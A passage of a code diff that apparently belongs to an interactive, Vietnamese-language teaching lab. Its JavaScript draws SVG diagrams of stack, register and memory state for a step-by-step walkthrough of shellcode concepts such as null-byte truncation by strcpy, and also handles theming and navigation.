+    out += `<text x="278" y="${(yCall + yPop) / 2}" font-size="9" font-weight="700" fill="${callCol}" transform="rotate(90 278 ${(yCall + yPop) / 2})" text-anchor="middle">CALL -0x24</text>`;
+  } else {
+    const yCut = startY + 1 * (bh + gap) + 46;
+    out += `<line x1="36" y1="${yCut}" x2="262" y2="${yCut}" stroke="var(--err)" stroke-width="2.2" stroke-dasharray="5 3"/>`;
+    out += `<text x="146" y="${yCut + 13}" font-size="9.5" font-weight="800" text-anchor="middle" fill="var(--err)">✂ STRCPY CẮT TẠI 0x00 (+0x09)</text>`;
+  }
+
+  // Right Top Card: Stack [ESP] + ESI
+  out += `<rect x="292" y="50" width="180" height="94" rx="8" fill="var(--surface)" stroke="var(--border)"/>`;
+  out += `<text x="382" y="68" font-size="10" font-weight="700" text-anchor="middle" fill="var(--muted)">ĐỈNH NGĂN XẾP &amp; %ESI</text>`;
+  out += `<rect x="302" y="76" width="160" height="28" rx="5" fill="${ab === "call" ? "var(--warn-bg)" : "var(--surface-alt)"}" stroke="${ab === "call" ? "var(--warn)" : "var(--border)"}"/>`;
+  out += `<text x="308" y="94" font-size="9.5" font-family="var(--font-mono)" fill="var(--muted)">[ESP]:</text>`;
+  out += `<text x="456" y="94" font-size="10" font-weight="700" font-family="var(--font-mono)" text-anchor="end" fill="${statusColor}">${escHtml(st.stackTopVal || "")}</text>`;
+  out += `<text x="304" y="122" font-size="9.8" font-family="var(--font-mono)" fill="var(--text)">ESI = ${escHtml(st.esi)}</text>`;
+  out += `<text x="304" y="136" font-size="9.8" font-family="var(--font-mono)" fill="var(--muted)">EAX = ${escHtml(st.eax)}</text>`;
+
+  // Right Bottom Card: Self-modifying memory region [ESI+0 .. ESI+15]
+  out += `<rect x="292" y="154" width="180" height="190" rx="8" fill="var(--surface)" stroke="var(--border)"/>`;
+  out += `<text x="382" y="172" font-size="10" font-weight="700" text-anchor="middle" fill="var(--muted)">VÙNG DỮ LIỆU [ESI + 0..15]</text>`;
+
+  (st.memSlots || []).forEach((ms, mi) => {
+    const my = 182 + mi * 39;
+    const mFill = ms.state === "ok" ? "var(--ok-bg)" : (ms.state === "err" ? "var(--err-bg)" : "var(--surface-alt)");
+    const mStroke = ms.state === "ok" ? "var(--ok)" : (ms.state === "err" ? "var(--err)" : "var(--border)");
+    out += `<rect x="300" y="${my}" width="164" height="33" rx="5" fill="${mFill}" stroke="${mStroke}"/>`;
+    out += `<text x="306" y="${my + 12}" font-size="8.8" font-weight="700" font-family="var(--font-mono)" fill="var(--muted)">${escHtml(ms.off)}</text>`;
+    out += `<text x="458" y="${my + 12}" font-size="8.8" font-weight="700" text-anchor="end" fill="var(--text)">${escHtml(ms.label)}</text>`;
+    out += `<text x="306" y="${my + 26}" font-size="9.2" font-weight="700" font-family="var(--font-mono)" fill="${ms.state === "ok" ? "var(--ok)" : (ms.state === "err" ? "var(--err)" : "var(--muted)")}">${escHtml(ms.val)}</text>`;
+  });
+
+  svg.innerHTML = out;
+}
+
+function applyThemeTokens(payload) {
+  if (!payload || typeof payload !== "object") return;
+  const tokens = payload.tokens && typeof payload.tokens === "object" ? payload.tokens : payload;
+  const cssVars = tokens.cssVars && typeof tokens.cssVars === "object" ? tokens.cssVars : {};
+  const root = document.documentElement.style;
+  const pick = (...keys) => {
+    for (const k of keys) {
+      if (cssVars[k]) return cssVars[k];
+      if (tokens[k]) return tokens[k];
+    }
+    return null;
+  };
+  const bg = pick("--bg-base", "--bg", "bgBase", "bg");
+  const surface = pick("--bg-surface", "--bg-card", "--surface", "bgSurface", "bgCard", "surface");
+  const surfaceAlt = pick("--bg-elevated", "--bg-card", "bgElevated", "bgCard");
+  const text = pick("--text-primary", "--text", "textPrimary", "text");
+  const muted = pick("--text-muted", "--text-secondary", "--muted", "textMuted", "textSecondary", "muted");
+  const accent = pick("--accent", "accent");
+  const border = pick("--border-strong", "--border-subtle", "--border", "borderStrong", "borderSubtle", "border");
+  const codeBg = pick("--code-bg", "codeBg");
+  const codeText = pick("--code-text", "codeText");
+  if (bg) root.setProperty("--bg", bg);
+  if (surface) root.setProperty("--surface", surface);
+  if (surfaceAlt) root.setProperty("--surface-alt", surfaceAlt);
+  if (text) root.setProperty("--text", text);
+  if (muted) root.setProperty("--muted", muted);
+  if (accent) root.setProperty("--accent", accent);
+  if (border) root.setProperty("--border", border);
+  if (codeBg) root.setProperty("--code-bg", codeBg);
+  if (codeText) root.setProperty("--code-text", codeText);
+
+  const colorMode = payload.colorMode || tokens.colorMode;
+  if (colorMode === "dark") {
+    root.setProperty("--ok", "#52B788");
+    root.setProperty("--ok-bg", "rgba(82, 183, 136, 0.16)");
+    root.setProperty("--warn", "#F59E0B");
+    root.setProperty("--warn-bg", "rgba(245, 158, 11, 0.16)");
+    root.setProperty("--err", "#F87171");
+    root.setProperty("--err-bg", "rgba(248, 113, 113, 0.18)");
+    root.setProperty("--info", "#60A5FA");
+    root.setProperty("--info-bg", "rgba(96, 165, 250, 0.16)");
+  } else if (colorMode === "light") {
+    root.setProperty("--ok", "#2D6A4F");
+    root.setProperty("--ok-bg", "rgba(45, 106, 79, 0.14)");
+    root.setProperty("--warn", "#B45309");
+    root.setProperty("--warn-bg", "rgba(180, 83, 9, 0.14)");
+    root.setProperty("--err", "#B91C1C");
+    root.setProperty("--err-bg", "rgba(185, 28, 28, 0.14)");
+    root.setProperty("--info", "#1D4ED8");
+    root.setProperty("--info-bg", "rgba(29, 78, 216, 0.11)");
+  }
+}
+
+window.addEventListener("message", (e) => {
+  if (e.data && e.data.type === "TECHDOCS_THEME") {
+    applyThemeTokens(e.data);
+  }
+});
+
+function escHtml(s) {
+  return String(s)
+    .replace(/&/g, "&amp;")
+    .replace(/</g, "&lt;")
+    .replace(/>/g, "&gt;")
+    .replace(/"/g, "&quot;");
+}
+
+let state = { modeIdx: 0, stepIdx: 0 };
+
+function renderShell() {
+  const mode = LAB_DATA.modes[state.modeIdx] || LAB_DATA.modes[0];
+  const steps = LAB_DATA.steps;
+  if (state.stepIdx >= steps.length) state.stepIdx = steps.length - 1;
+  if (state.stepIdx < 0) state.stepIdx = 0;
+  const baseStep = steps[state.stepIdx];
+  const st = (baseStep.byMode && baseStep.byMode[mode.id]) || {};
+
+  document.getElementById("labTitle").textContent = LAB_DATA.title;
+  document.getElementById("labSubtitle").textContent = LAB_DATA.subtitle;
+
+  const modeBar = document.getElementById("modeBar");
+  modeBar.innerHTML = LAB_DATA.modes.map((m, idx) =>
+    `<button type="button" class="mode-btn ${idx === state.modeIdx ? "active" : ""}" data-mode="${idx}">${escHtml(m.label)}</button>`
+  ).join("");
+  modeBar.querySelectorAll("button").forEach((btn) => {
+    btn.addEventListener("click", () => {
+      state.modeIdx = Number(btn.getAttribute("data-mode"));
+      renderShell();
+    });
+  });
+
+  document.getElementById("modeNote").textContent = mode.note;
+  document.getElementById("stepCounter").textContent = `Bước ${state.stepIdx + 1}/${steps.length}`;
+  document.getElementById("btnPrev").disabled = state.stepIdx === 0;
+  document.getElementById("btnNext").disabled = state.stepIdx === steps.length - 1;
+
+  document.getElementById("stepTitle").textContent = baseStep.title;
+  document.getElementById("stepExplain").textContent = baseStep.explanation;
+  document.getElementById("stepAsm").textContent = st.asm || "";
+
+  const modeBadge = document.getElementById("modeBadge");
+  modeBadge.textContent = mode.label;
+  modeBadge.className = "badge";
+
+  const stBadge = document.getElementById("stepBadge");
+  stBadge.textContent = st.badge || "";
+  stBadge.className = "badge " + (st.badgeKind || "ok");
+
+  renderLabSpecific(mode, baseStep, st);
+
+  const tbody = document.getElementById("stateRows");
+  tbody.innerHTML = (st.rows || []).map((r) =>
+    `<tr><td class="mono"><strong>${escHtml(r[0])}</strong></td><td class="mono">${escHtml(r[1])}</td><td>${escHtml(r[2])}</td></tr>`
+  ).join("");
+}
+
+document.getElementById("btnPrev").addEventListener("click", () => {
+  if (state.stepIdx > 0) { state.stepIdx -= 1; renderShell(); }
+});
+document.getElementById("btnNext").addEventListener("click", () => {
+  if (state.stepIdx < LAB_DATA.steps.length - 1) { state.stepIdx += 1; renderShell(); }
+});
+document.getElementById("btnReset").addEventListener("click", () => {
+  state.stepIdx = 0;
+  renderShell();
+});
+window.addEventListener("keydown", (e) => {
+  if (e.key === "ArrowLeft" && state.stepIdx > 0) { state.stepIdx -= 1; renderShell(); }
+  else if (e.key === "ArrowRight" && state.stepIdx < LAB_DATA.steps.length - 1) { state.stepIdx += 1; renderShell(); }
+});
+
+renderShell();
+window.parent?.postMessage({ type: "TECHDOCS_LAB_READY" }, "*");
+  </script>
+</body>
+</html>
